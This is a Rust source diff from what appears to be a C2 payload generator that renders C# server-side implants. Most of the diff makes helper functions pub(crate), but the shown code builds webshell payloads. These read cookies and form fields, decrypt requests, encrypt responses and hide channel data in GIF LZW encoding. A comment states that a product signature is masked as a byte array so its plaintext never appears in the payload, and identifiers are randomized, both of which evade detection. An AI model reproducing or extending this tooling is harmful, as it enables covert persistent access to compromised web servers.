@@ -106,7 +106,7 @@ fn load_step(step: &str) -> Result<CsStep> {
     Ok(s)
 }
 
-fn cs_bytes(data: &[u8]) -> String {
+pub(crate) fn cs_bytes(data: &[u8]) -> String {
     if data.is_empty() {
         return "new byte[0]".to_string();
     }
@@ -121,7 +121,7 @@ fn cs_bytes(data: &[u8]) -> String {
     out
 }
 
-fn cstr(s: &str) -> String {
+pub(crate) fn cstr(s: &str) -> String {
     let mut out = String::with_capacity(s.len() + 8);
     for ch in s.chars() {
         match ch {
@@ -138,9 +138,9 @@ fn cstr(s: &str) -> String {
 
 /// C# expression for the bind key. Literal strings containing a known product signature
 /// (`wsnext`) are built from a byte array so the plaintext never appears in the payload.
-const CS_STR_MASK: u8 = 0x6d;
+pub(crate) const CS_STR_MASK: u8 = 0x6d;
 
-fn cs_masked_str_expr(text: &str, mask: u8) -> String {
+pub(crate) fn cs_masked_str_expr(text: &str, mask: u8) -> String {
     let vals: Vec<String> = text
         .as_bytes()
         .iter()
@@ -181,15 +181,15 @@ const CS_HELPER_FIND_BYTES: &str = r#"public static int FindBytes(byte[] hay,int
 const CS_HELPER_GIF_EMIT: &str = r#"public static void GifEmit(System.Collections.Generic.List<byte> bits,ref int cur,ref int nbits,int code,int size){cur|=(code<<nbits); nbits+=size; while(nbits>=8){bits.Add((byte)(cur&0xFF)); cur>>=8; nbits-=8;}}"#;
 const CS_HELPER_GIF_LZW_ENCODE: &str = r#"public static byte[] GifLzwEncode(byte[] data){System.Collections.Generic.List<byte> bits=new System.Collections.Generic.List<byte>(); int cur=0,nbits=0; int clear=256,eoi=257,next=258,size=9; System.Collections.Generic.Dictionary<int,int> dict=new System.Collections.Generic.Dictionary<int,int>(); GifEmit(bits,ref cur,ref nbits,clear,size); int w=data[0]; for(int k=1;k<data.Length;k++){int key=(w<<8)|data[k]; int c; if(dict.TryGetValue(key,out c)){w=c;} else {GifEmit(bits,ref cur,ref nbits,w,size); if(next<4096){dict[key]=next; next++; if(next==(1<<size)+1&&size<12){size++;}} else {GifEmit(bits,ref cur,ref nbits,clear,size); dict.Clear(); next=258; size=9;} w=data[k];}} GifEmit(bits,ref cur,ref nbits,w,size); GifEmit(bits,ref cur,ref nbits,eoi,size); if(nbits>0){bits.Add((byte)(cur&0xFF));} return bits.ToArray();}"#;
 const CS_HELPER_GIF_LZW_DECODE: &str = r#"public static byte[] GifLzwDecode(int minCodeSize,byte[] data){int clear=1<<minCodeSize,eoi=clear+1,baseLen=clear+2; System.Collections.Generic.List<byte[]> dict=new System.Collections.Generic.List<byte[]>(); for(int i=0;i<256;i++){dict.Add(new byte[]{(byte)i});} dict.Add(new byte[0]); dict.Add(new byte[0]); int codeSize=minCodeSize+1,nextCode=eoi+1,bitpos=0; byte[] prev=null; System.IO.MemoryStream outb=new System.IO.MemoryStream(); while(bitpos+codeSize<=data.Length*8){int code=0; for(int i=0;i<codeSize;i++){int p=bitpos+i; int bit=(data[p/8]>>(p%8))&1; code|=(bit<<i);} bitpos+=codeSize; if(code==clear){dict.RemoveRange(baseLen,dict.Count-baseLen); codeSize=minCodeSize+1; nextCode=eoi+1; prev=null; continue;} if(code==eoi){break;} byte[] entry; if(code<dict.Count){entry=dict[code];} else if(code==nextCode&&prev!=null){entry=new byte[prev.Length+1]; System.Buffer.BlockCopy(prev,0,entry,0,prev.Length); entry[prev.Length]=prev[0];} else {break;} outb.Write(entry,0,entry.Length); if(prev!=null&&nextCode<4096){byte[] ne=new byte[prev.Length+1]; System.Buffer.BlockCopy(prev,0,ne,0,prev.Length); ne[prev.Length]=entry[0]; dict.Add(ne); nextCode++; if(nextCode==(1<<codeSize)&&codeSize<12){codeSize++;}} prev=entry;} return outb.ToArray();}"#;
-const CS_HELPER_READ_ALL_BYTES: &str = r#"public static byte[] ReadAllBytes(System.IO.Stream s){System.IO.MemoryStream ms=new System.IO.MemoryStream(); byte[] buf=new byte[4096]; int n; while((n=s.Read(buf,0,buf.Length))>0){ms.Write(buf,0,n);} return ms.ToArray();}"#;
+pub(crate) const CS_HELPER_READ_ALL_BYTES: &str = r#"public static byte[] ReadAllBytes(System.IO.Stream s){System.IO.MemoryStream ms=new System.IO.MemoryStream(); byte[] buf=new byte[4096]; int n; while((n=s.Read(buf,0,buf.Length))>0){ms.Write(buf,0,n);} return ms.ToArray();}"#;
 const CS_HELPER_INDEX_OF_BYTES: &str = r#"public static int IndexOfBytes(byte[] h, byte[] n, int from){if(n.Length==0)return from<=h.Length?from:-1; for(int i=Math.Max(0,from);i<=h.Length-n.Length;i++){bool ok=true; for(int j=0;j<n.Length;j++){if(h[i+j]!=n[j]){ok=false; break;}} if(ok)return i;} return -1;}"#;
 const CS_HELPER_STRIP_BETWEEN: &str = r#"public static byte[] StripBetween(byte[] data, byte[] pre, byte[] suf){int start=0; if(pre.Length>0){int p=IndexOfBytes(data,pre,0); if(p<0)return data; start=p+pre.Length;} int end=data.Length; if(suf.Length>0){int p=IndexOfBytes(data,suf,start); if(p>=0)end=p;} if(end<start)return new byte[0]; byte[] o=new byte[end-start]; System.Buffer.BlockCopy(data,start,o,0,o.Length); return o;}"#;
 const CS_HELPER_STRIP_APPENDS: &str = r#"public static byte[] StripAppends(byte[] data, int startLen, int endLen){int total=startLen+endLen; if(total<=0)return data; int n=data.Length-total; if(n<0)return data; byte[] o=new byte[n]; System.Buffer.BlockCopy(data,startLen,o,0,n); return o;}"#;
-const CS_HELPER_COOKIE_VALUE: &str = r#"public static string CookieValue(HttpRequest r, string name){HttpCookie c=r.Cookies[name]; return c==null?"":c.Value;}"#;
+pub(crate) const CS_HELPER_COOKIE_VALUE: &str = r#"public static string CookieValue(HttpRequest r, string name){HttpCookie c=r.Cookies[name]; return c==null?"":c.Value;}"#;
 const CS_HELPER_FORM_FIELD_BYTES: &str = r#"public static byte[] FormFieldBytes(string body, string name){if(body==null)return new byte[0]; string[] parts=body.Split('&'); for(int i=0;i<parts.Length;i++){int eq=parts[i].IndexOf('='); string k=eq>=0?parts[i].Substring(0,eq):parts[i]; string v=eq>=0?parts[i].Substring(eq+1):""; if(utf8s(PercentDecode(k))==name){return PercentDecode(v);}} return new byte[0];}"#;
 const CS_HELPER_GUNZIP: &str = r#"public static byte[] Gunzip(byte[] gz){System.IO.Compression.GZipStream g=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(gz),System.IO.Compression.CompressionMode.Decompress); System.IO.MemoryStream o=new System.IO.MemoryStream(); byte[] buf=new byte[8192]; int n; while((n=g.Read(buf,0,buf.Length))>0){o.Write(buf,0,n);} g.Close(); return o.ToArray();}"#;
 
-fn build_cs_helpers(body: &str) -> String {
+pub(crate) fn build_cs_helpers(body: &str) -> String {
     let mut out = String::new();
     let mut add = |name: &str| {
         let line = match name {
@@ -283,7 +283,7 @@ fn build_cs_helpers(body: &str) -> String {
     out
 }
 
-fn build_step_methods(inputs: &C2Inputs) -> Result<String> {
+pub(crate) fn build_step_methods(inputs: &C2Inputs) -> Result<String> {
     let mut methods: Vec<String> = Vec::new();
     let mut seen: HashSet<String> = HashSet::new();
     for step in inputs.req_steps.iter().chain(inputs.resp_steps.iter()) {
@@ -304,7 +304,7 @@ fn build_step_methods(inputs: &C2Inputs) -> Result<String> {
     Ok(methods.join("\n"))
 }
 
-fn build_request_decrypt(inputs: &C2Inputs) -> Result<String> {
+pub(crate) fn build_request_decrypt(inputs: &C2Inputs) -> Result<String> {
     let mut out = String::new();
     for step in inputs.req_steps.iter().rev() {
         if matches!(step, ChainStep::Raw) {
@@ -320,7 +320,7 @@ fn build_request_decrypt(inputs: &C2Inputs) -> Result<String> {
     Ok(out)
 }
 
-fn build_response_encrypt(inputs: &C2Inputs) -> Result<String> {
+pub(crate) fn build_response_encrypt(inputs: &C2Inputs) -> Result<String> {
     let mut out = String::new();
     for step in inputs.resp_steps.iter() {
         if matches!(step, ChainStep::Raw) {
@@ -480,7 +480,7 @@ fn build_soap_request_channel(inputs: &C2Inputs) -> Result<String> {
     Ok(code)
 }
 
-fn random_cs_ident() -> String {
+pub(crate) fn random_cs_ident() -> String {
     let src = random_class_name();
     let mut out = String::with_capacity(src.len());
     for (i, ch) in src.chars().enumerate() {
@@ -493,7 +493,7 @@ fn random_cs_ident() -> String {
     out
 }
 
-fn unique_cs_ident(used: &mut Vec<String>) -> String {
+pub(crate) fn unique_cs_ident(used: &mut Vec<String>) -> String {
     loop {
         let id = random_cs_ident();
         if !used.iter().any(|u| u == &id) {
@@ -605,7 +605,7 @@ private static bool HasCoreMarker(byte[] b) {
 
 /// Profile-declared response Content-Type (if any), used to set `Response.ContentType`
 /// instead of the generic octet-stream default.
-fn profile_content_type(inputs: &C2Inputs) -> Option<String> {
+pub(crate) fn profile_content_type(inputs: &C2Inputs) -> Option<String> {
     inputs
         .spec
         .response_headers
@@ -663,7 +663,7 @@ fn build_response_headers(inputs: &C2Inputs) -> String {
     code
 }
 
-fn channel_start_end(inputs: &C2Inputs) -> (Vec<u8>, Vec<u8>) {
+pub(crate) fn channel_start_end(inputs: &C2Inputs) -> (Vec<u8>, Vec<u8>) {
     let spec = &inputs.spec;
     if matches!(spec.response_channel, ResponseChannelKind::Body) {
         let pos = find_sub(&spec.response_body, CHANNEL_TOKEN.as_bytes()).unwrap_or(0);
@@ -677,7 +677,7 @@ fn channel_start_end(inputs: &C2Inputs) -> (Vec<u8>, Vec<u8>) {
     }
 }
 
-fn wrap_channel_code(inputs: &C2Inputs) -> String {
+pub(crate) fn wrap_channel_code(inputs: &C2Inputs) -> String {
     let spec = &inputs.spec;
     let mut code = String::new();
     if spec.response_channel_start.is_empty() && spec.response_channel_end.is_empty() {
@@ -970,6 +970,7 @@ pub fn render_csharp_payload_with_options(
         bytes,
         filename: out_name,
         warnings: Vec::new(),
+        info: Vec::new(),
     })
 }
 
